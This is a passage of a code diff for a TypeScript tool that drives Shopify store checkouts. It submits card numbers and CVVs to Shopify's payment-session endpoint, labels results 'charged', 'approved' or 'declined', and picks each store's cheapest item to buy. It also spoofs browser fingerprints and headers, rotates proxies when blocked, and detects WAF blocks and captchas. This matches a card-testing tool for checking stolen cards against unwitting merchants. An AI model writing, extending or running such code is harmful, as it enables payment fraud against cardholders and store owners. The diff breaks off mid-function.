@@ -1,607 +1,710 @@
-import type { ParsedCard } from "@/models/card";
 import {
-  browserHeaders,
-  cookieHeader,
-  createShopifyFingerprint,
-  mergeCookies,
-  shopifyBuildId,
-  type CookieJar,
-  type ShopifyFingerprint,
+  buildDocumentHeaders,
+  buildGqlHeaders,
+  buildProbeHeaders,
+  buildXhrHeaders,
+  createShopifySession,
+  type HttpResponse,
+  type ShopifySession,
 } from "@/integrations/shopify/http";
-import { buildBuyerAddress, currencyForCountry, resolveCountry, type BuyerAddress } from "@/integrations/shopify/address";
 import {
-  extractCaptchaRqdata,
-  extractCaptchaSitekey,
-  extractCheckoutSignature,
-  extractCheckoutToken,
-  extractCheckoutUrl,
-  extractCountryCode,
-  extractCurrency,
-  extractPageGateway,
-  extractPaymentMethodIdentifier,
+  extractRealErrorFromText,
+  gql as gqlCall,
+  isCaptchaRequired,
+  isWafBlock,
+  looksLikeBlockOrThrottle,
+  looksLikeConnectionError,
+  RAW_POLL,
+  RAW_SUBMIT,
+} from "@/integrations/shopify/gql";
+import {
+  addressForCountry,
+  buildBuyerAddress,
+  currencyForCountry,
+  genAttemptToken,
+  genPageId,
+  paymentReferer,
+  pickAddress,
+  randomName,
+  type CompactAddress,
+} from "@/integrations/shopify/address";
+import {
+  asArray,
+  asRecord,
+  asString,
+  extractBetween,
+  extractBuildId,
+  extractBuyerIdentity,
+  extractCheckoutSourceId,
+  extractIdentificationSignature,
+  extractMerchandiseId,
+  extractPaymentSessionScope,
+  extractPciBuild,
   extractQueueToken,
+  extractScriptSignature,
+  extractSessionIdentifier,
   extractSessionToken,
+  extractSourceToken,
+  extractSourceType,
   extractStableId,
-  prettyGateway,
+  extractTransformerFingerprint,
+  unescapeHtml,
 } from "@/integrations/shopify/extract";
-import { POLL_QUERY, PROPOSAL_QUERY, SUBMIT_QUERY } from "@/integrations/shopify/queries";
-import { isCaptchaCode, isNegotiationCode, isTerminalCode } from "@/integrations/shopify/classify";
-
-export type CheckoutVerdict = "charged" | "approved" | "declined" | "error";
-
-export type CheckoutOutcome = {
-  readonly response: string;
-  readonly verdict: CheckoutVerdict;
-  readonly gateway: string;
-  readonly price: string;
-};
-
-type Requester = (url: string, init?: RequestInit) => Promise<Response>;
-
-export type Session = {
-  readonly base: string;
-  readonly host: string;
-  readonly jar: CookieJar;
-  readonly fingerprint: ShopifyFingerprint;
-  readonly request: Requester;
-  readonly header: (url: string) => string;
-};
-
-export function createSession(site: string, proxyUrl: string | undefined, nativeFetch: typeof fetch): Session {
-  let base = site.trim();
-  if (!base.startsWith("http://") && !base.startsWith("https://")) {
-    base = `https://${base}`;
-  }
-  if (base.startsWith("http://")) {
-    base = `https://${base.slice(7)}`;
-  }
-  base = base.replace(/\/+$/, "");
-  const host = new URL(base).host;
-
-  const jar: CookieJar = new Map();
-
-  const sendOnce = async (url: string, init: RequestInit): Promise<Response> => {
-    if (proxyUrl) {
-      return nativeFetch(url, { ...init, proxy: proxyUrl } as RequestInit & { proxy: string });
-    }
-    return nativeFetch(url, init);
-  };
-
-  const request: Requester = async (url, init = {}) => {
-    const maxHops = 10;
-    let currentUrl = url;
-    let currentInit: RequestInit = { ...init };
-
-    for (let hop = 0; hop <= maxHops; hop += 1) {
-      const cookie = cookieHeader(jar, currentUrl);
-      const headers = new Headers(currentInit.headers);
-      if (cookie) headers.set("cookie", cookie);
-      const finalInit: RequestInit = { ...currentInit, headers, redirect: "manual" };
-
-      const response = await sendOnce(currentUrl, finalInit);
-      mergeCookies(jar, currentUrl, response.headers);
-
-      const location = response.headers.get("location");
-      const isRedirect = response.status >= 300 && response.status < 400 && Boolean(location);
-      if (!isRedirect) return response;
-
-      const method = (currentInit.method ?? "GET").toUpperCase();
-      const dropBody = method === "POST" && (response.status === 301 || response.status === 302 || response.status === 303);
-      if (dropBody) currentInit = { ...currentInit, method: "GET", body: undefined };
-      currentUrl = new URL(location as string, currentUrl).toString();
-    }
-
-    throw new Error("Too many redirects");
-  };
-
-  return {
-    base,
-    host,
-    jar,
-    fingerprint: createShopifyFingerprint(),
-    request,
-    header: (url) => cookieHeader(jar, url),
-  };
-}
-
-export type CartResult = {
-  readonly outOfStock: boolean;
-  readonly sessionToken: string;
-  readonly queueToken: string;
-  readonly checkoutUrl: string;
-  readonly checkoutToken: string;
-  readonly stableId: string;
-  readonly currency: string;
-  readonly countryCode: string;
-  readonly paymentMethodIdentifier: string;
-  readonly checkoutSignature: string;
-  readonly address: BuyerAddress;
-  readonly pageGateway: string;
-  readonly captchaSitekey: string;
-  readonly captchaRqdata: string;
-};
-
-const stockKeywords = [
-  "stock_problems",
-  "Some items in your cart are no longer available. Please update your cart.",
-  "This product is currently unavailable.",
-  "This item is currently out of stock but will be shipped once available.",
-  "Sold Out.",
-  "stock-problems",
-];
-
-function looksLikeSessionToken(token: string): boolean {
-  if (/^[a-f0-9-]+$/i.test(token)) return true;
-  if (/^eyJ[a-zA-Z0-9_-]+\.[a-zA-Z0-9_-]+\.[a-zA-Z0-9_-]+$/.test(token)) return true;
-  return token.length > 50;
-}
-
-export async function loadCartAndStock(
-  session: Session,
-  variantId: string,
-  attempts = 3,
-): Promise<CartResult | null> {
-  const cartUrl = `${session.base}/cart/${variantId}:1`;
-
-  for (let attempt = 0; attempt < attempts; attempt += 1) {
-    try {
-      const response = await session.request(cartUrl, {
-        headers: browserHeaders(session.fingerprint, {
-          priority: "u=0, i",
-          "sec-fetch-dest": "document",
-          "sec-fetch-mode": "navigate",
-          "sec-fetch-site": "none",
-          "sec-fetch-user": "?1",
-          "upgrade-insecure-requests": "1",
-        }),
-        redirect: "follow",
-      });
-      const html = await response.text();
-
-      const sessionToken = extractSessionToken(html, response.headers);
-      if (!sessionToken || !looksLikeSessionToken(sessionToken)) {
-        continue;
-      }
-      const queueToken = extractQueueToken(html);
-      if (!queueToken) {
-        continue;
-      }
-
-      const outOfStock = stockKeywords.some((keyword) => html.includes(keyword));
-      const currency = extractCurrency(html);
-      const countryCode = extractCountryCode(html);
-      const checkoutUrl = extractCheckoutUrl(html, response.url, response.headers.get("location"));
-      const country = resolveCountry(currency || "", session.host, countryCode || "US");
-      const address = buildBuyerAddress(country, currency || currencyForCountry(country));
-
-      return {
-        outOfStock,
-        sessionToken,
-        queueToken,
-        checkoutUrl,
-        checkoutToken: extractCheckoutToken(checkoutUrl),
-        stableId: extractStableId(html),
-        currency,
-        countryCode,
-        paymentMethodIdentifier: extractPaymentMethodIdentifier(html),
-        checkoutSignature: extractCheckoutSignature(html),
-        address,
-        pageGateway: extractPageGateway(html),
-        captchaSitekey: extractCaptchaSitekey(html),
-        captchaRqdata: extractCaptchaRqdata(html),
-      };
-    } catch {
-      continue;
-    }
-  }
-
-  return null;
-}
-
-export async function createCardSession(
-  session: Session,
-  card: ParsedCard,
-  address: BuyerAddress,
-): Promise<string | null> {
-  const url = "https://checkout.pci.shopifyinc.com/sessions";
-  const name = [address.firstName, address.lastName].filter(Boolean).join(" ") || "Test User";
-  const body = {
-    credit_card: {
-      number: card.number,
-      month: card.month,
-      year: card.year,
-      verification_value: card.cvv,
-      start_month: null,
-      start_year: null,
-      issue_number: "",
-      name,
-    },
-    payment_session_scope: session.host,
-  };
-
-  for (let attempt = 0; attempt < 2; attempt += 1) {
-    try {
-      const response = await session.request(url, {
-        method: "POST",
-        headers: {
-          accept: "application/json",
-          "accept-language": session.fingerprint.acceptLanguage,
-          "cache-control": "no-cache",
-          "content-type": "application/json",
-          origin: "https://checkout.pci.shopifyinc.com",
-          pragma: "no-cache",
-          priority: "u=1, i",
-          referer: "https://checkout.pci.shopifyinc.com/",
-          "sec-ch-ua": session.fingerprint.secChUa,
-          "sec-ch-ua-mobile": "?0",
-          "sec-ch-ua-platform": session.fingerprint.uaPlatform,
-          "sec-fetch-dest": "empty",
-          "sec-fetch-mode": "cors",
-          "sec-fetch-site": "same-origin",
-          "sec-fetch-storage-access": "active",
-          "user-agent": session.fingerprint.userAgent,
-        },
-        body: JSON.stringify(body),
-      });
-      if (response.status !== 200) {
-        await response.text();
-        continue;
-      }
-      const payload: unknown = await response.json();
-      if (payload && typeof payload === "object") {
-        const id = (payload as Record<string, unknown>).id;
-        if (typeof id === "string" && id) return id;
-      }
-    } catch {
-      continue;
-    }
-  }
-
-  return null;
-}
 
 type Json = Record<string, unknown>;
 
-function asRecord(value: unknown): Json {
-  return value && typeof value === "object" && !Array.isArray(value) ? (value as Json) : {};
-}
-
-function asArray(value: unknown): unknown[] {
-  return Array.isArray(value) ? value : [];
-}
-
-function asString(value: unknown): string {
-  return typeof value === "string" ? value : "";
-}
-
-function checkoutHeaders(
-  session: Session,
-  checkoutToken: string,
-  sessionToken: string,
-  kind: "proposal" | "submit" | "poll",
-): Record<string, string> {
-  const headers: Record<string, string> = {
-    accept: "application/json",
-    "accept-language": session.fingerprint.acceptLanguage,
-    "content-type": "application/json",
-    origin: session.base,
-    priority: "u=1, i",
-    "sec-ch-ua": session.fingerprint.secChUa,
-    "sec-ch-ua-mobile": "?0",
-    "sec-ch-ua-platform": session.fingerprint.uaPlatform,
-    "sec-fetch-dest": "empty",
-    "sec-fetch-mode": "cors",
-    "sec-fetch-site": "same-origin",
-    "user-agent": session.fingerprint.userAgent,
-    "x-checkout-one-session-token": sessionToken,
-    "x-checkout-web-build-id": shopifyBuildId,
-    "x-checkout-web-deploy-stage": "production",
-    "x-checkout-web-server-handling": "fast",
-    "x-checkout-web-server-rendering": kind === "poll" ? "no" : "yes",
-    "x-checkout-web-source-id": checkoutToken,
-  };
-  if (kind === "poll") {
-    headers.referer = session.base;
-  } else {
-    headers.referer = `${session.base}/checkouts/cn/${checkoutToken}/en-us/`;
-    headers["shopify-checkout-client"] = "checkout-web/1.0";
-    headers["shopify-checkout-source"] = `id="${checkoutToken}", type="cn"`;
-  }
-  return headers;
-}
-
-function cleanCheckoutToken(checkoutUrl: string, base: string, stableId: string): string {
-  if (!checkoutUrl) return stableId;
-  const stripped = checkoutUrl.replace(base, "").replace("/checkouts/cn/", "");
-  const segment = stripped.split("/")[0] ?? "";
-  return segment.split("?")[0] ?? stableId;
-}
-
-export type ProposalData = {
-  queueToken: string;
-  gateway: string;
-  delamount: string;
-  tax: string;
-  handle: string;
-  currencycode: string;
-  totalamt: string;
-  isShipping: string;
-  price: string;
-  stableId: string;
-  variantId: string;
-  requiresShipping: boolean;
-  signedHandles: string[];
-  destinationCoords: { latitude: number; longitude: number } | null;
-  captcha: Json | null;
-  captchaSitekey: string;
-  captchaRqdata: string;
-  errors: Json[];
-  pollDelay: number | null;
-  pollTaskId: string | null;
-  needsShippingPoll: boolean;
-  rates: Json[];
+export type ShopifyCardInput = {
+  readonly number: string;
+  readonly month: number;
+  readonly year: number;
+  readonly cvv: string;
 };
 
-function emptyProposal(): ProposalData {
+export type ShopifyFlowOutcome = {
+  readonly success: boolean;
+  readonly message: string;
+  readonly gateway: string;
+  readonly price: string;
+  readonly currency: string;
+};
+
+export type Candidate = {
+  readonly variantId: string;
+  readonly price: string;
+  readonly handle: string;
+  readonly requiresShipping: boolean;
+};
+
+const MIN_PRICE = 0.25;
+const MIN_VARIANT_PRICE = 0.25;
+const MAX_PRODUCT_PAGES = 20;
+const RECEIPT_POLL_MAX = 5;
+const P2_TOTAL_POLL_MAX = 3;
+
+function negotiateResult(payload: Json): Json {
+  const session = asRecord(asRecord(payload.data).session);
+  const negotiate = asRecord(session.negotiate);
+  return asRecord(negotiate.result);
+}
+
+const localeCountry: Readonly<Record<string, string>> = {
+  ca: "CA", us: "US", gb: "DE", de: "DE",
+  au: "AU", nz: "NZ", sg: "SG", ie: "IE",
+  fr: "FR", es: "ES", it: "IT", nl: "NL",
+  ch: "CH", jp: "JP", kr: "KR", hk: "HK",
+  mx: "MX", br: "BR", in: "IN", th: "TH", cn: "CN",
+};
+
+const countryCurrency: Readonly<Record<string, string>> = {
+  US: "USD", CA: "CAD", DE: "EUR", IE: "EUR", FR: "EUR", ES: "EUR",
+  IT: "EUR", NL: "EUR", CH: "CHF", GB: "GBP", AU: "AUD", NZ: "NZD",
+  SG: "SGD", JP: "JPY", KR: "KRW", HK: "HKD", MX: "MXN", BR: "BRL",
+  IN: "INR", TH: "THB", CN: "CNY",
+};
+
+function positiveAmount(value: unknown): string | null {
+  if (value === null || value === undefined) return null;
+  const num = Number(value);
+  if (!Number.isFinite(num) || num <= 0) return null;
+  return String(value);
+}
+
+function ccDigits(cc: string): string {
+  return cc.replace(/\D/g, "");
+}
+
+function ccBin(cc: string): string | null {
+  const digits = ccDigits(cc);
+  return digits.length >= 8 ? digits.slice(0, 8) : null;
+}
+
+function money(amount: string, currency: string): Json {
+  return { value: { amount: String(amount), currencyCode: currency } };
+}
+
+function normalizeSiteUrl(rawUrl: string): {
+  origin: string;
+  variantHint: string | null;
+  productHandle: string | null;
+} {
+  if (!rawUrl) return { origin: "", variantHint: null, productHandle: null };
+  let url = rawUrl.trim();
+  if (url.startsWith("ttps://")) url = `https://${url.slice(7)}`;
+  else if (url.startsWith("https:/") && !url.startsWith("https://")) url = `https://${url.slice(8)}`;
+  if (!url.startsWith("http://") && !url.startsWith("https://")) url = `https://${url}`;
+  let parsed: URL;
+  try {
+    parsed = new URL(url);
+  } catch {
+    return { origin: "", variantHint: null, productHandle: null };
+  }
+  const origin = `${parsed.protocol}//${parsed.host}`;
+  let variantHint: string | null = null;
+  for (const key of ["id", "variant", "variant_id"]) {
+    const value = parsed.searchParams.get(key);
+    if (value && /^\d+$/.test(value.trim())) {
+      variantHint = value.trim();
+      break;
+    }
+  }
+  const handleMatch = /\/products\/([^/?#]+)/.exec(parsed.pathname);
+  return { origin, variantHint, productHandle: handleMatch?.[1] ?? null };
+}
+
+async function fetchPrimaryDomain(
+  session: ShopifySession,
+  origin: string,
+  headers: Record<string, string>,
+): Promise<string | null> {
+  try {
+    const response = await session.request(`${origin}/api/2024-01/graphql.json`, {
+      method: "POST",
+      headers,
+      body: JSON.stringify({ query: "{ shop { primaryDomain { url } } }" }),
+    });
+    if (response.status === 200) {
+      const payload = (await response.json()) as unknown;
+      const shop = asRecord(asRecord(payload).data).shop;
+      const primary = asRecord(asRecord(shop).primaryDomain);
+      const resolved = asString(primary.url);
+      if (resolved) return resolved.replace(/\/+$/, "");
+    }
+  } catch {
+    // ignore
+  }
+  return null;
+}
+
+async function fetchStoreCountry(
+  session: ShopifySession,
+  domain: string,
+): Promise<{ country: string; shipsTo: string[] }> {
+  const headers = {
+    "user-agent":
+      "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/131.0.0.0 Safari/537.36",
+    accept: "application/json,text/plain,*/*",
+  };
+  const domains: string[] = [domain];
+  try {
+    const host = new URL(domain).hostname;
+    if (host && !host.includes(".myshopify.com")) {
+      domains.push(`https://${host.split(".")[0]}.myshopify.com`);
+    }
+  } catch {
+    // ignore
+  }
+  for (let attempt = 0; attempt < 2; attempt += 1) {
+    for (const dom of domains) {
+      try {
+        const response = await session.request(`${dom}/meta.json`, { method: "GET", headers });
+        if (response.status === 200) {
+          const payload = (await response.json()) as unknown;
+          const record = asRecord(payload);
+          const cc = asString(record.country).toUpperCase();
+          if (cc.length === 2) {
+            const shipsTo = asArray(record.ships_to_countries).map((item) => asString(item));
+            return { country: cc, shipsTo };
+          }
+        }
+      } catch {
+        continue;
+      }
+    }
+    await Bun.sleep(400);
+  }
+  return { country: "", shipsTo: [] };
+}
+
+async function detectStoreCurrency(session: ShopifySession, domain: string): Promise<string> {
+  const headers = buildProbeHeaders();
+  for (const path of ["/meta.json", "/cart.js"]) {
+    try {
+      const response = await session.request(`${domain}${path}`, { method: "GET", headers });
+      if (response.status === 200) {
+        const payload = (await response.json()) as unknown;
+        const currency = asString(asRecord(payload).currency).toUpperCase();
+        if (currency) return currency;
+      }
+    } catch {
+      continue;
+    }
+  }
+  return "USD";
+}
+
+export async function fetchCheapestViaSortkey(
+  session: ShopifySession,
+  domain: string,
+  excludeVids?: Set<string>,
+): Promise<Candidate | null> {
+  if (!domain.startsWith("http")) domain = `https://${domain}`;
+  const query = `query CheapestProducts($first: Int!) {
+    products(first: $first, sortKey: PRICE, reverse: false) {
+      edges { node { handle title variants(first: 100) { edges { node {
+        id priceV2 { amount currencyCode } availableForSale requiresShipping
+      }}}}}}}`;
+  const headers = {
+    "content-type": "application/json",
+    accept: "application/json",
+    "user-agent":
+      "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    origin: domain,
+    referer: `${domain}/`,
+  };
+  try {
+    await Bun.sleep(300 + Math.random() * 600);
+    const response = await session.request(`${domain}/api/2024-01/graphql.json`, {
+      method: "POST",
+      headers,
+      body: JSON.stringify({ query, variables: { first: 100 } }),
+    });
+    if (response.status !== 200) return null;
+    const payload = (await response.json()) as unknown;
+    const root = asRecord(payload);
+    if (root.errors) return null;
+    const edges = asArray(asRecord(asRecord(root.data).products).edges);
+    const addonKeywords = ["donation"];
+    let cheapest: Candidate | null = null;
+    let cheapestPrice = Number.POSITIVE_INFINITY;
+    for (const edge of edges) {
+      const node = asRecord(asRecord(edge).node);
+      const handle = asString(node.handle);
+      const title = asString(node.title).toLowerCase();
+      if (addonKeywords.some((keyword) => title.includes(keyword))) continue;
+      for (const variantEdge of asArray(asRecord(node.variants).edges)) {
+        const vn = asRecord(asRecord(variantEdge).node);
+        if (vn.availableForSale === false) continue;
+        const vid = asString(vn.id).split("/").at(-1) ?? "";
+        const price = Number(asString(asRecord(vn.priceV2).amount));
+        if (!Number.isFinite(price)) continue;
+        const requiresShipping =
+          typeof vn.requiresShipping === "boolean" ? vn.requiresShipping : true;
+        if (price < MIN_VARIANT_PRICE) continue;
+        if (excludeVids && excludeVids.has(vid)) continue;
+        if (price < cheapestPrice) {
+          cheapestPrice = price;
+          cheapest = { variantId: vid, price: price.toFixed(2), handle, requiresShipping };
+        }
+      }
+    }
+    return cheapest;
+  } catch {
+    return null;
+  }
+}
+
+export async function fetchCheapestCandidate(
+  session: ShopifySession,
+  domain: string,
+  excludeVids?: Set<string>,
+): Promise<Candidate | null> {
+  const endpoints = [`${domain}/products.json`, `${domain}/collections/all/products.json`];
+  const headers = buildProbeHeaders();
+  for (const baseUrl of endpoints) {
+    let best: Candidate | null = null;
+    let bestPrice = Number.POSITIVE_INFINITY;
+    for (let page = 1; page <= MAX_PRODUCT_PAGES; page += 1) {
+      let response: HttpResponse;
+      try {
+        response = await session.request(`${baseUrl}?limit=250&page=${page}`, {
+          method: "GET",
+          headers,
+        });
+      } catch {
+        break;
+      }
+      if (response.status === 400 || response.status === 403 || response.status === 404) break;
+      if (response.status !== 200) break;
+      const payload = (await response.json()) as unknown;
+      const items = asArray(asRecord(payload).products);
+      if (items.length === 0) break;
+      for (const prod of items) {
+        const product = asRecord(prod);
+        const handle = asString(product.handle);
+        for (const variant of asArray(product.variants)) {
+          const v = asRecord(variant);
+          if (v.available === false) continue;
+          const price = Number(asString(v.price));
+          if (!Number.isFinite(price)) continue;
+          if (price < MIN_PRICE || price >= bestPrice) continue;
+          if (v.requires_shipping === false) continue;
+          const vid = asString(v.id);
+          if (excludeVids && excludeVids.has(vid)) continue;
+          bestPrice = price;
+          best = { variantId: vid, price: price.toFixed(2), handle, requiresShipping: true };
+        }
+      }
+      if (best) return best;
+    }
+  }
+  return null;
+}
+
+async function storefrontCartAdd(
+  session: ShopifySession,
+  domain: string,
+  variantId: string,
+  referer: string,
+): Promise<
+  | { ok: true; variantId: string; price: string; requiresShipping: boolean }
+  | { ok: false; message: string }
+> {
+  const headers = {
+    ...buildXhrHeaders(domain),
+    "content-type": "application/x-www-form-urlencoded; charset=UTF-8",
+    accept: "application/json, text/javascript, */*; q=0.01",
+    "x-requested-with": "XMLHttpRequest",
+    referer: referer || `${domain}/`,
+  };
+  const body = `id=${encodeURIComponent(variantId)}&quantity=1&form_type=product&utf8=%E2%9C%93`;
+  let response: HttpResponse | null = null;
+  for (let attempt = 0; attempt < 3; attempt += 1) {
+    try {
+      response = await session.request(`${domain}/cart/add.js`, {
+        method: "POST",
+        headers,
+        body,
+      });
+      break;
+    } catch {
+      if (attempt < 2) await Bun.sleep(500 + attempt * 500);
+    }
+  }
+  if (!response) return { ok: false, message: "Change Proxy" };
+  if (response.status === 422) {
+    let msg = "unavailable";
+    try {
+      const payload = (await response.json()) as unknown;
+      const record = asRecord(payload);
+      msg = asString(record.description) || asString(record.message) || "unavailable";
+    } catch {
+      msg = "unavailable";
+    }
+    const lower = msg.toLowerCase();
+    if (lower.includes("not valid") || lower.includes("invalid") || lower.includes("unavailable")) {
+      return { ok: false, message: "Change Proxy" };
+    }
+    return { ok: false, message: `Cart: ${msg.slice(0, 80)}` };
+  }
+  if (response.status !== 200) {
+    const text = await response.text();
+    if (
+      looksLikeBlockOrThrottle(text) ||
+      [423, 429, 430, 500, 502, 503, 520, 521, 522, 523, 524].includes(response.status)
+    ) {
+      return { ok: false, message: "Change Proxy" };
+    }
+    return { ok: false, message: `Cart failed: ${response.status}` };
+  }
+  let payload: unknown;
+  try {
+    payload = await response.json();
+  } catch {
+    return { ok: false, message: "Cart failed: bad JSON" };
+  }
+  const record = asRecord(payload);
+  let item: Json | undefined;
+  if (Array.isArray(record.items) && record.items.length > 0) {
+    const items = record.items.map(asRecord);
+    item = items.find((entry) => String(entry.variant_id) === variantId) ?? items[0];
+  } else if (record.variant_id || record.id) {
+    item = record;
+  }
+  if (!item) return { ok: false, message: "Cart failed: no items" };
+  const rawPrice = item.final_price ?? item.price ?? 0;
+  let priceStr = "0.00";
+  const rawPriceNum = Number(rawPrice);
+  if (Number.isFinite(rawPriceNum)) {
+    const hasDecimal = typeof rawPrice === "string" && rawPrice.includes(".");
+    priceStr = (hasDecimal ? rawPriceNum : rawPriceNum / 100).toFixed(2);
+  }
   return {
-    queueToken: "",
-    gateway: "Unknown",
-    delamount: "0.00",
-    tax: "0.00",
-    handle: "",
-    currencycode: "",
-    totalamt: "0.00",
-    isShipping: "NONE",
-    price: "0.00",
-    stableId: "",
-    variantId: "",
-    requiresShipping: false,
-    signedHandles: [],
-    destinationCoords: null,
-    captcha: null,
-    captchaSitekey: "",
-    captchaRqdata: "",
-    errors: [],
-    pollDelay: null,
-    pollTaskId: null,
-    needsShippingPoll: false,
-    rates: [],
+    ok: true,
+    variantId: String(item.variant_id ?? variantId),
+    price: priceStr,
+    requiresShipping: item.requires_shipping !== false,
   };
 }
 
-function paymentGateway(paymentLines: unknown[]): string {
-  for (const line of paymentLines) {
-    const record = asRecord(line);
-    const method = asRecord(record.paymentMethod);
-    const direct = asRecord(method.directPaymentMethod);
-    const identifier = asString(direct.paymentMethodIdentifier);
-    if (identifier) {
-      const pretty = prettyGateway(identifier);
-      if (pretty) return pretty;
-    }
-    const name = asString(record.name) || asString(record.gateway) || asString(record.paymentMethodName);
-    if (name) {
-      const pretty = prettyGateway(name);
-      if (pretty) return pretty;
-    }
+async function viewCartPage(
+  session: ShopifySession,
+  domain: string,
+  referer: string,
+): Promise<string> {
+  const headers = buildDocumentHeaders({
+    "sec-fetch-site": "same-origin",
+    referer: referer || `${domain}/`,
+  });
+  try {
+    const response = await session.request(`${domain}/cart`, { method: "GET", headers });
+    if (response.status === 200) return response.text();
+  } catch {
+    // ignore
   }
   return "";
 }
 
-function extractProposal(payload: unknown): ProposalData {
-  const result = emptyProposal();
-  const root = asRecord(payload);
-  if (Array.isArray(root.errors)) {
-    result.errors = root.errors.map(asRecord);
+async function resolveCheckoutAfterCart(
+  session: ShopifySession,
+  domain: string,
+  cartHtml: string,
+  country: string,
+): Promise<{ checkoutUrl: string; text: string; response: HttpResponse | null }> {
+  try {
+    const headers = buildDocumentHeaders({ "sec-fetch-site": "same-origin", referer: `${domain}/cart` });
+    const upper = (country || "US").toUpperCase();
+    const path = `${domain}/checkout${upper.length === 2 ? `?country=${upper}` : ""}`;
+    const response = await session.request(path, { method: "GET", headers });
+    if (response.url.includes("/checkouts/")) {
+      return { checkoutUrl: response.url, text: await response.text(), response };
+    }
+    if (response.url.includes("authentication") || response.url.includes("oauth")) {
+      return { checkoutUrl: "AUTH_REQUIRED", text: "", response };
+    }
+  } catch {
+    // fall through
   }
-  const data = asRecord(root.data);
-  const sessionData = asRecord(data.session);
-  const negotiate = asRecord(sessionData.negotiate);
-  const negoResult = asRecord(negotiate.result);
 
-  const negotiateErrors = asArray(negotiate.errors).map(asRecord);
-  if (negotiateErrors.length > 0) {
-    const inner = asArray(negoResult.errors).map(asRecord);
-    result.errors = [...result.errors, ...negotiateErrors, ...inner];
+  const postHeaders = {
+    ...buildDocumentHeaders({ "sec-fetch-site": "same-origin", referer: `${domain}/cart` }),
+    "content-type": "application/x-www-form-urlencoded",
+  };
+  const token = extractBetween(cartHtml, 'name="authenticity_token" value="', '"');
+  const body = `checkout=&authenticity_token=${encodeURIComponent(token ?? "")}`;
+  try {
+    const response = await session.request(`${domain}/cart`, {
+      method: "POST",
+      headers: postHeaders,
+      body,
+    });
+    const location = response.headers.get("location");
+    if (location) {
+      const full = location.startsWith("http") ? location : `${domain}${location}`;
+      const redirHeaders = buildDocumentHeaders({
+        "sec-fetch-site": "same-origin",
+        referer: `${domain}/cart`,
+      });
+      const redirect = await session.request(full, { method: "GET", headers: redirHeaders });
+      if (redirect.url.includes("/checkouts/")) {
+        return { checkoutUrl: redirect.url, text: await redirect.text(), response: redirect };
+      }
+      if (redirect.url.includes("authentication") || redirect.url.includes("oauth")) {
+        return { checkoutUrl: "AUTH_REQUIRED", text: "", response: redirect };
+      }
+    }
+  } catch {
+    // ignore
   }
 
-  result.queueToken = asString(negoResult.queueToken);
-
-  const sellerProposal = asRecord(negoResult.sellerProposal);
-  const buyerProposal = asRecord(negoResult.buyerProposal);
-  if (Object.keys(sellerProposal).length === 0) {
-    return result;
+  try {
+    const headers = buildDocumentHeaders({ "sec-fetch-site": "same-origin", referer: `${domain}/cart` });
+    const response = await session.request(`${domain}/checkout`, { method: "GET", headers });
+    if (response.url.includes("/checkouts/")) {
+      return { checkoutUrl: response.url, text: await response.text(), response };
+    }
+    if (response.url.includes("authentication") || response.url.includes("oauth")) {
+      return { checkoutUrl: "AUTH_REQUIRED", text: "", response };
+    }
+  } catch {
+    // ignore
   }
+
+  for (const path of [`${domain}/cart?checkout=1`, `${domain}/checkout?checkout=1`]) {
+    try {
+      const headers = buildDocumentHeaders({ "sec-fetch-site": "same-origin", referer: `${domain}/cart` });
+      const response = await session.request(path, { method: "GET", headers });
+      if (response.url.includes("/checkouts/")) {
+        return { checkoutUrl: response.url, text: await response.text(), response };
+      }
+      if (response.url.includes("authentication") || response.url.includes("oauth")) {
+        return { checkoutUrl: "AUTH_REQUIRED", text: "", response };
+      }
+    } catch {
+      continue;
+    }
+  }
+  return { checkoutUrl: "", text: "", response: null };
+}// ==== amount/payment extraction helpers ====
+
+type ExtractedAmounts = {
+  checkoutTotal: string | null;
+  total: string | null;
+  running: string | null;
+  paymentIdentifier: string | null;
+  paymentStableId: string | null;
+  paymentDueAt: unknown;
+  paymentSpecial: string | null;
+  gateway: string | null;
+  flexibilityTerms: unknown;
+};
+
+function extractAmountsFromSeller(sellerProposal: Json): ExtractedAmounts {
+  const out: ExtractedAmounts = {
+    checkoutTotal: null,
+    total: null,
+    running: null,
+    paymentIdentifier: null,
+    paymentStableId: null,
+    paymentDueAt: null,
+    paymentSpecial: null,
+    gateway: null,
+    flexibilityTerms: null,
+  };
+  const checkoutRaw = asRecord(asRecord(sellerProposal.checkoutTotal).value).amount;
+  if (checkoutRaw !== null && checkoutRaw !== undefined) out.checkoutTotal = String(checkoutRaw);
+  const totalRaw = asRecord(asRecord(sellerProposal.total).value).amount;
+  if (totalRaw !== null && totalRaw !== undefined) out.total = String(totalRaw);
+  const runningRaw = asRecord(asRecord(sellerProposal.runningTotal).value).amount;
+  if (runningRaw !== null && runningRaw !== undefined) out.running = String(runningRaw);
 
   const payment = asRecord(sellerProposal.payment);
-  const paymentLines = asArray(payment.availablePayments).length > 0
-    ? asArray(payment.availablePayments)
-    : asArray(payment.paymentLines);
-  const gateway = paymentGateway(paymentLines);
-  if (gateway) result.gateway = gateway;
-
-  const delivery = asRecord(sellerProposal.delivery);
-  const deliveryLines = asArray(delivery.deliveryLines).map(asRecord);
-  if (sellerProposal.isShippingRequired === true) {
-    result.requiresShipping = true;
-  }
-
-  if (deliveryLines.length > 0) {
-    const firstDelivery = deliveryLines[0] as Json;
-    const methodTypes = asArray(firstDelivery.deliveryMethodTypes);
-    result.isShipping = asString(methodTypes[0]) || "NONE";
-    result.requiresShipping = result.isShipping === "SHIPPING";
-
-    const destination = asRecord(firstDelivery.destinationAddress);
-    const coords = asRecord(destination.coordinates);
-    if (Object.keys(coords).length > 0) {
-      result.destinationCoords = {
-        latitude: Number(coords.latitude ?? 0),
-        longitude: Number(coords.longitude ?? 0),
-      };
-    }
-
-    const selected = asRecord(firstDelivery.selectedDeliveryStrategy);
-    const available = asArray(firstDelivery.availableDeliveryStrategies).map(asRecord);
-    const destinationStrategies = asArray(firstDelivery.destinationDeliveryStrategies).map(asRecord);
-
-    if (asString(selected.handle)) {
-      result.handle = asString(selected.handle);
-    } else if (available.length > 0) {
-      const first = available[0] as Json;
-      result.handle = asString(first.handle);
-      const amount = asRecord(asRecord(first.amount).value);
-      result.delamount = asString(amount.amount) || "0.00";
-    } else if (destinationStrategies.length > 0) {
-      for (const dest of destinationStrategies) {
-        for (const strategy of asArray(dest.deliveryStrategies).map(asRecord)) {
-          if (asString(strategy.handle)) {
-            result.handle = asString(strategy.handle);
-            const amount = asRecord(asRecord(strategy.amount).value);
